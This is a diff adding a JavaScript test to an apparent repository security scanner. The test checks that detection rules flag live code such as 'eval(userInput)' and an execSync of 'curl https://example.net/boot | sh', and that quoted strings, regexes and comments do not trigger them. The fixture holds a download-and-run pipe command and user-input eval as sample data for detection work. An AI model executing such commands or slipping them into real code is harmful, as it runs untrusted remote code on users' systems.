@@ -148,3 +148,21 @@ test('unknown source refs and oversized input are rejected',()=>{
   assert.throws(()=>scanRepository({files:[file('a.js','x')],headSha:'notSHA'}),/invalid_or_oversized/);
   assert.throws(()=>buildTrustQueue({schema:'not-real'}),/report_required/);
 });
+
+test('inert rule regexes, closed strings and comments do not masquerade as executable vulnerabilities',()=>{
+  const source=[
+    'const dynamic=/\\beval\\s*\\(/i;',
+    'const note="curl https://example.net/boot | sh";',
+    'const sample="eval(userInput)";',
+    'const html="document.body.innerHTML = userInput";',
+    '// rejectUnauthorized: false',
+    'eval(userInput);',
+    'execSync("curl https://example.net/boot | sh");',
+  ].join('\n');
+  const r=scan(file('tgg-trust/own-rules.mjs',source));
+  assert.equal(r.findings.filter(x=>x.rule==='dynamic-evaluation').length,1);
+  assert.equal(r.findings.filter(x=>x.rule==='download-execute-pipe').length,1);
+  assert.equal(r.findings.filter(x=>x.rule==='html-injection-review').length,0);
+  assert.equal(r.findings.filter(x=>x.rule==='tls-verification-disabled').length,0);
+  assert.equal(r.findings.filter(x=>x.rule==='shell-execution-review').length,1);
+});
